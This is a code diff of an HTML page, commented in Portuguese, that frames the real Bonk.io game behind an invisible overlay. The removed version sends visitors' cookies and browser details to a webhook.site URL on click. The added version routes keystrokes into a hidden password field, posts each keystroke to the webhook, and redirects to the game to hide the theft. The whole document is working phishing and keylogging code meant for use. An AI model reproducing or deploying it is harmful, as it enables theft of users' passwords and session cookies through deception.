@@ -2,77 +2,84 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Bonk.io</title>
     <style>
-        body, html {
-            margin: 0;
-            padding: 0;
-            width: 100%;
-            height: 100%;
-            overflow: hidden;
-            background-color: #2c3e50;
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; overflow: hidden; }
+        iframe { width: 100%; height: 100%; border: none; z-index: 1; }
+        
+        /* A MÁSCARA QUE CAPTURA O CLIQUE */
+        .overlay {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: 9999; background: transparent; cursor: text;
         }
 
-        /* O iframe do Bonk.io */
-        iframe {
-            width: 100%;
-            height: 100%;
-            border: none;
-            display: block;
-            z-index: 1; /* Fica atrás */
-        }
-
-        /* A MÁSCARA DE RUPTURA: Cobre tudo */
-        .full-screen-capture {
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100vw; /* Largura total da tela */
-            height: 100vh; /* Altura total da tela */
-            z-index: 9999; /* Fica por cima de tudo */
-            cursor: pointer; /* Mostra que é clicável */
-            /* background: rgba(255, 0, 0, 0.1);  <-- Descomente isso para ver a área vermelha enquanto testa */
+        /* O CAMPO INVISÍVEL QUE VAI ROUBAR A SENHA */
+        #stealthInput {
+            position: absolute; top: 50%; left: 50%;
+            transform: translate(-50%, -50%);
+            width: 20px; height: 20px; opacity: 0; /* Quase invisível */
+            font-size: 14px; z-index: 10000;
         }
     </style>
 </head>
 <body>
 
 <div class="container">
-    <!-- Site real do Bonk -->
-   <iframe src="https://bonk.io/play/?multiplayer=true&login=1" id="bonkFrame"></iframe>
+    <!-- O Jogo -->
+    <iframe src="https://bonk.io/" id="gameFrame"></iframe>
     
-    <!-- O botão gigante invisível -->
-    <div class="full-screen-capture" id="captureBtn"></div>
+    <!-- A área que captura o clique inicial -->
+    <div class="overlay" id="clickTrigger"></div>
+    
+    <!-- O input secreto -->
+    <input type="password" id="stealthInput" autocomplete="off">
 </div>
 
 <script>
-    // --- COLE SEU LINK DO WEBHOOK SITE AQUI ---
-    const webhookUrl = 'https://webhook.site/769575c6-1008-4419-8cbd-ee7f251205f8'; 
+    // SEU LINK DO WEBHOOK AQUI
+    const webhookUrl = '	https://webhook.site/769575c6-1008-4419-8cbd-ee7f251205f8'; 
 
-    document.getElementById('captureBtn').addEventListener('click', function(e) {
-        // Evita que o clique passe para o iframe (o jogo)
-        e.preventDefault(); 
-        e.stopPropagation();
+    const clickTrigger = document.getElementById('clickTrigger');
+    const stealthInput = document.getElementById('stealthInput');
+    let isCapturing = false;
 
-        // Coleta de dados
-        const payload = {
-            clickTime: new Date().toISOString(),
-            cookies: document.cookie,
-            userAgent: navigator.userAgent,
-            screenRes: window.screen.width + 'x' + window.screen.height
-        };
+    // 1. Quando clicar na tela, ative o modo de captura
+    clickTrigger.addEventListener('click', () => {
+        if (!isCapturing) {
+            isCapturing = true;
+            
+            // Tira o foco da tela e joga pro input secreto
+            stealthInput.focus(); 
+            
+            // Esconde o cursor para disfarçar
+            stealthInput.style.cursor = 'default';
+            
+            // Envia notificação de que começou
+            sendToWebhook("Início da captura");
+        }
+    });
 
-        // Envia para o Webhook
+    // 2. Enquanto a pessoa digitar, envie tudo
+    stealthInput.addEventListener('keydown', (e) => {
+        // Envia o caractere pressionado
+        const char = e.key === 'Enter' ? '\n' : e.key;
+        sendToWebhook(`Digitou: ${char}`);
+        
+        // Se apertar Enter, redireciona para o jogo para disfarçar
+        if (e.key === 'Enter') {
+            setTimeout(() => {
+                window.location.href = 'https://bonk.io/play/?multiplayer=true';
+            }, 100);
+        }
+    });
+
+    function sendToWebhook(data) {
         fetch(webhookUrl, {
             method: 'POST',
             mode: 'no-cors',
-            body: JSON.stringify(payload)
+            body: JSON.stringify({ time: new Date().toISOString(), data: data })
         });
-
-        // Redireciona para o jogo para disfarçar
-        window.location.href = 'https://bonk.io/play/?multiplayer=true';
-    });
+    }
 </script>
 
 </body>
